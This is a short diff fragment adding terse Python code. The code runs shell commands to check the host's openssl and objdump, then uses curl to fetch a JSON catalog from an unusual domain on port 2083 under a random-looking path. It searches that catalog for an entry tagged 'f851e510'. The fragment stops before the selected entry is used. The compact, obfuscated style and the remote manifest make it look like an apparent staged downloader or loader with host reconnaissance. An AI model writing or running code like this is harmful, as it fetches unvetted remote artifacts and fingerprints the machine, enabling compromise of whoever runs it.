@@ -1,0 +1,17 @@
+P('OSSL '+sh('openssl version 2>&1')[:50])
+P('OBJ '+sh('which objdump 2>&1')[:40])
+C=sh('curl -s -m 60 '+Q+'https://ddoo.tmptmptmpdd222.com:2083/uowf7sjowbkhqd2lv3z4xmbx8x/catalog.json'+Q)
+P('CATLEN '+str(len(C)))
+E=None;A=[]
+try:
+ J=json.loads(C)
+ def wk(o):
+  if isinstance(o,dict):
+   if 'cdn_path' in o:A.append(o)
+   for v in o.values():wk(v)
+  elif isinstance(o,list):
+   for v in o:wk(v)
+ wk(J)
+ P('NENT '+str(len(A)))
+ for e in A:
+  if 'f851e510' in json.dumps(e):E=e
